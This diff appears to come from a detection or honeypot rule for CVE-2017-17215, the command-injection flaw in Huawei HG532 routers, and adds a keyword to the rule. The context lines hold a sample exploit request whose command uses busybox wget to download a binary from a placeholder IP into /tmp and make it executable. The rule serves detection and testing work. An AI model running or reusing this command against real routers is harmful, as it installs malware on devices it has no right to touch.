@@ -19,6 +19,7 @@ class Cve_2017_17215(Rule):
         Route('POST', contains='/ctrlt/DeviceUpgrade_1',
               extract=Extract('body', r'<NewStatusURL>\$\((.*)\)</NewStatusURL>')),
     )
+    keywords = ('HG532',)
     samples = (
         Sample('POST', '/ctrlt/DeviceUpgrade_1', port=37215, body=SAMPLE_BODY,
                command='/bin/busybox wget -g 203.0.113.5 -l /tmp/kh -r /mips; /bin/busybox chmod 777 /tmp/kh; '
